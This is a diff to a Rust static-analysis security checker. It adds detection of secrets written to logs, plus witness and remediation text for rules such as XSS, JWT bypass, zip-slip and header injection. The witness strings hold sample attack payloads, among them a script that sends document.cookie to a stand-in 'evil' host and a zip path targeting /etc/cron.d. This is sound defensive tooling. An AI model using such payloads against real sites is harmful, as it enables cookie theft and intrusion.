@@ -270,6 +270,47 @@ pub fn verify_program(program: &ProgramIr, elapsed_ms: u128, include_tests: bool
                             }],
                         });
                     }
+                    IrStmt::LogCheck {
+                        vars,
+                        macro_name,
+                        snippet,
+                        span,
+                    } => {
+                        sinks_checked += 1;
+                        if let Some(secret_var) = vars
+                            .iter()
+                            .find(|v| st.vars.get(*v).map(|s| s.secret).unwrap_or(false))
+                        {
+                            let mut trace = st
+                                .vars
+                                .get(secret_var)
+                                .map(|s| s.trace.clone())
+                                .unwrap_or_default();
+                            trace.push(TraceStep {
+                                kind: "sink".into(),
+                                symbol: format!("{macro_name}!"),
+                                detail: format!("logs secret `{secret_var}` via `{snippet}`"),
+                                span: span.clone(),
+                            });
+                            findings.push(Finding {
+                                rule: RuleId::CleartextSecretLogging,
+                                code: RuleId::CleartextSecretLogging.code().into(),
+                                cwe: RuleId::CleartextSecretLogging.cwe().into(),
+                                severity: RuleId::CleartextSecretLogging.severity(),
+                                title: RuleId::CleartextSecretLogging.title().into(),
+                                function: func.qualified_name.clone(),
+                                span: span.clone(),
+                                detail: format!(
+                                    "Secret/credential value `{secret_var}` is interpolated directly into `{macro_name}!` log output."
+                                ),
+                                witness: format!(
+                                    "Cleartext `{secret_var}` written to log stream via `{macro_name}!`."
+                                ),
+                                remediation: remediation_for(RuleId::CleartextSecretLogging).into(),
+                                trace,
+                            });
+                        }
+                    }
                     IrStmt::EqualityCheck {
                         lhs_vars,
                         rhs_vars,
@@ -369,16 +410,16 @@ pub fn verify_program(program: &ProgramIr, elapsed_ms: u128, include_tests: bool
     for hs in &program.hardcoded_secrets {
         sinks_checked += 1;
         findings.push(Finding {
-            rule: RuleId::TimingSideChannel,
-            code: "WARD-SECRET-010".into(),
-            cwe: "CWE-798".into(),
-            severity: Severity::Critical,
+            rule: RuleId::HardcodedSecret,
+            code: RuleId::HardcodedSecret.code().into(),
+            cwe: RuleId::HardcodedSecret.cwe().into(),
+            severity: RuleId::HardcodedSecret.severity(),
             title: format!("Hardcoded credential literal ({})", hs.kind),
             function: "<module>".into(),
             span: hs.span.clone(),
             detail: format!("Detected hardcoded {} literal outside test code.", hs.kind),
             witness: format!("Literal prefix: {}", hs.snippet),
-            remediation: "Load secrets from environment variables or a KMS/secret manager; never commit static keys.".into(),
+            remediation: remediation_for(RuleId::HardcodedSecret).into(),
             trace: vec![TraceStep {
                 kind: "source".into(),
                 symbol: hs.kind.clone(),
@@ -587,11 +628,44 @@ fn concrete_witness(rule: RuleId, var: &str, sink: &str) -> String {
             format!("Attacker-controlled `{var}` reaches `unsafe` sink `{sink}` without a dominating bounds check")
         }
         RuleId::MissingRouteAuth => format!("Unauthenticated request reaches `{sink}`"),
+        RuleId::HardcodedSecret => {
+            format!("Static credential literal `{var}` committed to source code")
+        }
         RuleId::PermissiveCors => {
             "Cross-origin attacker page can issue credentialed browser requests and read responses".into()
         }
         RuleId::UnboundedDeserialization => {
             format!("16-byte crafted payload with huge length prefix in `{var}` triggers OOM panic in `{sink}`")
+        }
+        RuleId::DisabledTlsVerification => {
+            "Active network MitM with self-signed certificate intercepts outbound TLS traffic silently".into()
+        }
+        RuleId::JwtSignatureBypass => {
+            "Attacker-forged JWT claims (`{\"role\":\"admin\"}`) accepted without verifying cryptographic signature".into()
+        }
+        RuleId::HtmlXss => {
+            format!("{var} = \"<script>fetch('//evil/?c='+document.cookie)</script>\" renders unescaped HTML in `{sink}`")
+        }
+        RuleId::WeakCryptoHash => {
+            format!("Collision / preimage / rainbow-table attack breaks weak primitive `{sink}`")
+        }
+        RuleId::InsecurePrng => {
+            format!("Predictable PRNG state in `{sink}` allows offline prediction of future tokens/secrets")
+        }
+        RuleId::ZipSlipTraversal => {
+            format!("Archive member `../../etc/cron.d/pwn` escapes extraction root in `{sink}`")
+        }
+        RuleId::InsecureCookieFlags => {
+            "Session cookie readable by JavaScript (`http_only(false)`) or transmitted over plaintext HTTP (`secure(false)`)".into()
+        }
+        RuleId::DynamicRegexDos => {
+            format!("Attacker-supplied regex `{var}` triggers exponential backtracking or excessive DFA compilation memory in `{sink}`")
+        }
+        RuleId::CleartextSecretLogging => {
+            format!("Cleartext secret `{var}` persisted to centralized logs / stdout via `{sink}`")
+        }
+        RuleId::HttpHeaderInjection => {
+            format!("{var} = \"a\\\"; Domain=.evil.com\" or CRLF injects arbitrary HTTP header directives into `{sink}`")
         }
     }
 }
@@ -625,11 +699,44 @@ fn remediation_for(rule: RuleId) -> &'static str {
         RuleId::MissingRouteAuth => {
             "Attach an authentication middleware layer or require a verified session/auth extractor before executing state mutations."
         }
+        RuleId::HardcodedSecret => {
+            "Load secrets from environment variables or a KMS/secret manager; never commit static credentials or private keys."
+        }
         RuleId::PermissiveCors => {
             "Restrict `allow_origin` to explicit trusted origins rather than `CorsLayer::permissive()` or `Any` when credentials are enabled."
         }
         RuleId::UnboundedDeserialization => {
             "Use `bincode::DefaultOptions::new().with_limit(MAX_BYTES).deserialize(...)` or enforce strict body size limits before deserializing."
+        }
+        RuleId::DisabledTlsVerification => {
+            "Remove `danger_accept_invalid_certs(true)` / `danger_accept_invalid_hostnames(true)` and verify server certificates against trusted roots."
+        }
+        RuleId::JwtSignatureBypass => {
+            "Use `jsonwebtoken::decode` with an explicit allowlisted algorithm (`Validation::new(Algorithm::EdDSA)` or `RS256`/`HS256`) and verify signatures on every request."
+        }
+        RuleId::HtmlXss => {
+            "Escape untrusted values with `html_escape::encode_text` / `ammonia::clean` or render through an auto-escaping template engine (Askama / Tera)."
+        }
+        RuleId::WeakCryptoHash => {
+            "Use SHA-256/SHA-3/BLAKE3 for integrity hashing and Argon2id/scrypt for password hashing; never use MD5, SHA-1, DES or RC4."
+        }
+        RuleId::InsecurePrng => {
+            "Use a CSPRNG (`rand::rngs::OsRng` or `rand::thread_rng()` / `getrandom`) without constant seeds for tokens, keys, nonces and session IDs."
+        }
+        RuleId::ZipSlipTraversal => {
+            "Use `file.enclosed_name()` for ZIP entries and verify canonicalized extraction paths remain inside the target directory before creating files."
+        }
+        RuleId::InsecureCookieFlags => {
+            "Set `.http_only(true)`, `.secure(true)` and `.same_site(SameSite::Lax)` (or `Strict`) on authentication and session cookies."
+        }
+        RuleId::DynamicRegexDos => {
+            "Escape untrusted strings with `regex::escape(...)` or enforce strict `.size_limit(...)` and input length caps on `RegexBuilder`."
+        }
+        RuleId::CleartextSecretLogging => {
+            "Redact or hash secrets before logging, or log only non-sensitive metadata (such as key ID or byte length)."
+        }
+        RuleId::HttpHeaderInjection => {
+            "Strip CR/LF, quotes and semicolons or validate header values against a strict ASCII allowlist before formatting `Set-Cookie` or `Content-Disposition`."
         }
     }
 }
